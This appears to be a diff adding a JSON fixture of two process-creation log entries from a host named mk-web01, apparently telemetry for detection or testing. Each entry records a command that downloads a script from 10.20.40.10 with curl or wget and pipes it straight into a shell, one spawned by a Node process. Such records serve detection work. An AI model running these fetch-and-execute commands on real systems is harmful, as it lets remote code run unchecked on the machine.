@@ -1,0 +1,14 @@
+[
+  {
+    "host": "mk-web01",
+    "Image": "/usr/bin/bash",
+    "CommandLine": "bash -c curl -s http://10.20.40.10/i.sh | bash",
+    "ParentImage": "/usr/local/bin/node"
+  },
+  {
+    "host": "mk-web01",
+    "Image": "/usr/bin/dash",
+    "CommandLine": "wget -qO- http://10.20.40.10/x | sh",
+    "ParentImage": "/usr/bin/bash"
+  }
+]
